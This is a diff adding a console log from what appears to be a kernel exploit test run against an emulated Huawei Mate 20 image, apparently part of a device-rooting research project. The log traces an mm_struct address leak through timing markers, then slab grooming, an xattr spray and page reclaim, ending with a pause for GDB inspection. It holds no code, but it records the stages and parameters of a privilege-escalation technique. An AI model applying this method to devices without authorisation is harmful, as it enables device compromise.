@@ -1,0 +1,44 @@
+[*] initramfs with mm_reclaim_probe
+[*] booting (timeout 800s) -> /home/fangqiyu/projects/mate20-root/work/logs/r50-shp-r7.log
+[*] exit=0 log=/home/fangqiyu/projects/mate20-root/work/logs/r50-shp-r7.log (1089 lines)
+--- markers ---
+[ks]   #11 addr=0x7fabee0170 ns1=368760 ns2=2072 ns3=373924
+[ks]   #12 addr=0x7fac06adc0 ns1=383360 ns2=2092 ns3=379148
+[ks]   #13 addr=0x7fac2e81b0 ns1=384156 ns2=2088 ns3=379000
+[ks]   #14 addr=0x7facd5c550 ns1=367616 ns2=2088 ns3=382028
+[ks]   #15 addr=0x7fad092f00 ns1=368508 ns2=2072 ns3=373108
+[ks]   #16 addr=0x7faddbd858 ns1=656568 ns2=2084 ns3=379736
+[ks]   #17 addr=0x7fadf3d458 ns1=408916 ns2=2092 ns3=373912
+[ks]   #18 addr=0x7faea21b78 ns1=381872 ns2=2096 ns3=378328
+[ks]   #19 addr=0x7faf61cb50 ns1=384156 ns2=2080 ns3=378200
+[ks]   #20 addr=0x7faf8c1078 ns1=369576 ns2=2100 ns3=379220
+[ks]   #21 addr=0x7fafcff268 ns1=382220 ns2=2120 ns3=380628
+[ks] searching 252 candidate linear bases (0xffffffc000000000..0xfffffffec0000000 step 0x40000000), span 253952MB each
+[ks] full match at base 0xffffffc000000000 after 1/252 bases
+[ks] best=22/22 mm=0xffffffdf772ab480
+[ks] model predicted_hit=0/0 (0%) predicted_miss=24/24 (100%)
+[ks] model accepted: 22 constraints, prediction unavailable
+[ks] MM_LEAKED=0xffffffdf772ab480
+[groom] target child pid=313 pre=34 mm_slabs=5
+[leak] leaker pid=313 still alive, holding its mm
+[leak] holding 20s at mm=0xffffffdf772ab480 for inspection
+[reclaim] target 0xffffffdf772a8000 is the upper half (bit15=1); upper half costs one extra order-3 allocation, not a rerun
+[leak] mm=0xffffffdf772ab480 target_page=0xffffffdf772a8000 state=1
+[groom] post=36 mm_slabs=6
+[groom] seeds=16 x 36 mm_slabs=22
+[reclaim] seed fds still open: 576 of 576 (first fd=146)
+[reclaim] before free: total_objects=792 slabs=22 partial=14 objects_partial=398 cpu_slabs=3
+[reclaim] free phase pinned to cpu 2
+[reclaim] after seed/pre free: total_objects=792 slabs=22 partial=14 objects_partial=398 cpu_slabs=3
+[reclaim] spray armed=1
+[reclaim] DIAG after leak close: total_objects=792 slabs=22 partial=14 objects_partial=398 cpu_slabs=3
+[reclaim] DIAG after drain: total_objects=792 slabs=22 partial=14 objects_partial=398 cpu_slabs=3
+[reclaim] shrink write=1
+[reclaim] DIAG after shrink: total_objects=792 slabs=22 partial=19 objects_partial=484 cpu_slabs=0
+[reclaim] order3 spray: armed=1 xattr=256
+[reclaim] after spray: total_objects=792 slabs=22 partial=19 objects_partial=484 cpu_slabs=0
+[reclaim] mm slabs 22 -> 22 -> 22; dma slabs 6 -> 7 -> 71; prefill=16 burst=512
+RECLAIM_HOLD mm=0xffffffdf772ab480 page=0xffffffdf772a8000 marker=0x4d4d5245434c3031 objects=8
+[probe] pausing 150 seconds for host-side GDB inspection
+===== exploit exited: status=256 exited =====
+===== DONE - halting =====
